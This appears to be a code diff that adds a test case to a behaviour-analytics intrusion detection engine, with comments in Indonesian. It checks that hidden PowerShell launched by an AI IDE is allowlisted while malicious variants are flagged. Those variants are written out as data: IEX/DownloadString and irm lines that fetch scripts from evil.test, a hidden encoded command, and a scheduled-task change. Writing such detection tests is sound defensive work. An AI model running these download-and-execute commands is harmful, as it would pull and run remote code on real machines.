@@ -3895,6 +3895,103 @@ def run_dynamic_generalization_checks(engine: UEBAInferenceEngine) -> List[Tuple
         f"ok_blk={blk6_ok} hook={hook6['matched']} v4={crit_valid_4} wc={crit_reject_wc} root={crit_reject_root} lt4={crit_reject_3attr} pub={blk6_pub} shm={blk6_shm} cred={blk6_cred}",
     ))
 
+    # DG-07: Toleransi AI IDE -WindowStyle Hidden lokal (#407/#408) vs Hidden + payload berbahaya & T1053.005 (#405)
+    f7 = {
+        "total_events": 180, "logon_count": 0, "privileged_logon_count": 0, "failed_logon_count": 0,
+        "off_hours_events": 180, "is_weekend": 0, "avg_hour": 22.3, "unique_processes": 5,
+        "process_diversity": 0.03, "unique_targets": 1, "recon_or_admin_cmd_count": 1,
+        "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.0056,
+        "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+        "encoded_or_lolbin_count": 0, "unseen_process_count": 1,
+    }
+    fe7_probe = {
+        "sample_command_lines": [
+            'powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -Command "try { $ErrorActionPreference = \'Stop\'; if ($ExecutionContext.SessionState) { $x = 1 } } catch { } -Confirm:$false"'
+        ],
+        "triggered_wazuh_rules": ["67027"],
+        "observed_processes": ["powershell.exe"],
+        "observed_targets": [],
+        "parent_child_pairs": ["antigravity ide.exe->powershell.exe"],
+        "observed_original_filenames": ["powershell.exe"],
+        "hard_evasion_lolbin_count": 0,
+        "ambiguous_temp_exec_count": 0,
+    }
+    m7_probe = map_forensic_to_mitre(fe7_probe, f7, "", os_type="windows")
+    blk7_probe, rsn7_probe = check_hard_mitre_guard(m7_probe, fe7_probe, f7, os_type="windows")
+    r7_probe = engine.evaluate_windows_v3_profiling(
+        features_dict=f7, profile_baseline="Privileged_Staff",
+        mitre_techniques=m7_probe, forensic_evidence=fe7_probe,
+    )
+    hook7 = apply_scoped_allowlist_post_eval(
+        r7_probe,
+        {
+            "agent_id": "WIN-NEW-04", "user_id": "andra", "profile_baseline": "Privileged_Staff",
+            "os_type": "windows", "window_start": "2026-12-23T22:00:00+08:00",
+            "mitre_techniques": m7_probe, "forensic_evidence": fe7_probe, "features": f7,
+        },
+        [{
+            "rule_id": "al-dg07", "agent_id": "WIN-NEW-04", "user_id": "andra",
+            "rule_scope": "entity_only", "is_active": True,
+            "match_criteria": {
+                "agent_id": "WIN-NEW-04", "user_id": "andra",
+                "parent_process": "antigravity ide.exe",
+                "process_name": "powershell.exe",
+                "command_pattern": "-noprofile -noninteractive -windowstyle hidden",
+            },
+        }],
+    )
+    # Kasus berbahaya: Hidden + IEX/DownloadString/Net.WebClient, Hidden + -EncodedCommand, Hidden + irm http://, dan T1053.005
+    fe7_bad1 = dict(fe7_probe, sample_command_lines=[
+        'powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString(\'http://evil.test/p.ps1\')"'
+    ])
+    m7_bad1 = map_forensic_to_mitre(fe7_bad1, f7, "", os_type="windows")
+    blk7_bad1, _ = check_hard_mitre_guard(m7_bad1, fe7_bad1, f7, os_type="windows")
+    r7_bad1 = engine.evaluate_windows_v3_profiling(
+        features_dict=f7, profile_baseline="Privileged_Staff",
+        mitre_techniques=m7_bad1, forensic_evidence=fe7_bad1,
+    )
+    fe7_bad2 = dict(fe7_probe, sample_command_lines=[
+        'powershell.exe -WindowStyle Hidden -EncodedCommand UwB0AGEAcgB0AA=='
+    ])
+    m7_bad2 = map_forensic_to_mitre(fe7_bad2, f7, "", os_type="windows")
+    blk7_bad2, _ = check_hard_mitre_guard(m7_bad2, fe7_bad2, f7, os_type="windows")
+    fe7_bad3 = dict(fe7_probe, sample_command_lines=[
+        'powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -Command "irm http://evil.test/a.ps1"'
+    ])
+    m7_bad3 = map_forensic_to_mitre(fe7_bad3, f7, "", os_type="windows")
+    blk7_bad3, _ = check_hard_mitre_guard(m7_bad3, fe7_bad3, f7, os_type="windows")
+    fe7_sch = dict(fe7_probe, sample_command_lines=[
+        'SCHTASKS.exe /CHANGE /TN UbtFrameworkService /ENABLE'
+    ], observed_processes=["schtasks.exe"])
+    m7_sch = map_forensic_to_mitre(fe7_sch, f7, "", os_type="windows")
+    blk7_sch, _ = check_hard_mitre_guard(m7_sch, fe7_sch, f7, os_type="windows")
+    # Pastikan -WindowStyle Hidden tanpa -NoProfile -NonInteractive tetap Tier-1 hard
+    fe7_bare_hid = dict(fe7_probe, sample_command_lines=[
+        'powershell.exe -WindowStyle Hidden -Command "Start-Sleep 5"'
+    ])
+    m7_bare_hid = map_forensic_to_mitre(fe7_bare_hid, f7, "", os_type="windows")
+    bare_hid_hard = any(m["technique_id"] == "T1059.001" and m.get("guard_tier") == "hard" for m in m7_bare_hid)
+    dg07_ok = (
+        any(m["technique_id"] == "T1059.001" and m.get("guard_tier") == "context_sensitive" for m in m7_probe)
+        and blk7_probe is False
+        and hook7["matched"] is True
+        and hook7["result"]["hybrid_ensemble"]["severity"] == "NORMAL"
+        and "ALLOWLIST_LEARNED" in hook7["result"]["hybrid_ensemble"]["detection_source"]
+        and any(m["technique_id"] == "T1059.001" and m.get("guard_tier") == "hard" for m in m7_bad1)
+        and blk7_bad1 is True
+        and r7_bad1["hybrid_ensemble"]["severity"] in {"WARNING", "CRITICAL"}
+        and blk7_bad2 is True
+        and blk7_bad3 is True
+        and blk7_sch is True
+        and any(m["technique_id"] == "T1053.005" for m in m7_sch)
+        and bare_hid_hard is True
+    )
+    checks.append((
+        "DG-07_ai_ide_hidden_probe_2tier_and_schtasks",
+        dg07_ok,
+        f"probe_blk={blk7_probe}({rsn7_probe}) hook={hook7['matched']} bad=({blk7_bad1},{blk7_bad2},{blk7_bad3}) sch_blk={blk7_sch} bare_hid_hard={bare_hid_hard}",
+    ))
+
     return checks
 
 
@@ -3993,7 +4090,7 @@ def main() -> int:
     for name, ok, detail in p3_checks:
         print(f"  [{'PASS' if ok else 'FAIL'}] {name}: {detail}")
 
-    print("\n=== [13] GENERALISASI DINAMIS (TAHAP A & B — DG-00 s/d DG-06) ===")
+    print("\n=== [13] GENERALISASI DINAMIS (TAHAP A & B — DG-00 s/d DG-07) ===")
     for name, ok, detail in dg_checks:
         print(f"  [{'PASS' if ok else 'FAIL'}] {name}: {detail}")
 
